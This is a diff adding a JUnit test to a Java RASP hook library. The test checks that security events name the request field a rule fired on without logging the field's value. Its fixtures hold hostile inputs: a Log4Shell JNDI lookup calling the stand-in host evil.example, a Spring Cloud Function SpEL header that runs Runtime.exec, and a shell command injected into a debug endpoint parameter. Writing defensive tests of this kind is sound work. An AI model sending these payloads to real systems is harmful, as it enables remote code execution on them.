@@ -10,6 +10,8 @@ import java.nio.charset.StandardCharsets;
 import java.nio.file.Files;
 import java.nio.file.Path;
 import java.util.Collections;
+import java.util.Enumeration;
+import java.util.LinkedHashMap;
 import java.util.Map;
 import org.junit.jupiter.api.AfterEach;
 import org.junit.jupiter.api.BeforeEach;
@@ -123,6 +125,60 @@ final class Java8RequestBodyTest {
     for (String secret : new String[] {"hunter2", "Secret", "username", "password"}) {
       assertFalse(recorded.contains(secret), "the event carries " + secret + ": " + recorded);
     }
+  }
+
+  /** The same table as OhMyRaspHooksRequestBodyTest's on the primary. */
+  @Test
+  void aRequestRuleNamesTheFieldItDecidedOnWithoutItsValue() throws Exception {
+    String jndi = "${jndi:ldap://evil.example/a}";
+    // The note's value is a word of the rule's own details.
+    assertNames("q", new FormRequest("/app/ping", "note", "parameter").field("q", jndi));
+    assertNames("x-api-version", new FormRequest("/app/ping", "note", "header").header("x-api-version", jndi));
+    assertNames("spring.cloud.function.routing-expression", new FormRequest("/app/ping", "note", "hello")
+        .header("spring.cloud.function.routing-expression", "T(java.lang.Runtime).getRuntime().exec('id')"));
+    assertNames("exePath", new FormRequest("/app/rest/debug/processes", "exePath", "touch /tmp/x"));
+  }
+
+  private static void assertNames(String field, FormRequest request) throws Exception {
+    Path log = log();
+    Java8RaspHooks.beforeHttpRequest(request);
+    Java8RaspHooks.afterHttpRequest();
+    String recorded = read(log);
+    assertTrue(recorded.contains("\"input_field\":\"" + field + "\""), recorded);
+    assertFalse(recorded.contains("input_value"), recorded);
+  }
+
+  /** A POST whose container parsed a form body: the parameters are not in the query string. */
+  public static final class FormRequest {
+    private final String uri;
+    private final Map<String, String[]> form = new LinkedHashMap<String, String[]>();
+    private final Map<String, String> headers = new LinkedHashMap<String, String>();
+
+    FormRequest(String uri, String name, String value) {
+      this.uri = uri;
+      headers.put("content-type", "application/x-www-form-urlencoded");
+      field(name, value);
+    }
+
+    FormRequest field(String name, String value) {
+      form.put(name, new String[] {value});
+      return this;
+    }
+
+    FormRequest header(String name, String value) {
+      headers.put(name, value);
+      return this;
+    }
+
+    public String getMethod() { return "POST"; }
+    public String getRequestURI() { return uri; }
+    public String getQueryString() { return null; }
+    public Map<String, String[]> getParameterMap() { return form; }
+    public Enumeration<String> getHeaderNames() { return Collections.enumeration(headers.keySet()); }
+    public String getHeader(String name) { return headers.get(name.toLowerCase(java.util.Locale.ROOT)); }
+    public String getContentType() { return headers.get("content-type"); }
+    public String getCharacterEncoding() { return "UTF-8"; }
+    public long getContentLengthLong() { return 40; }
   }
 
   @Test
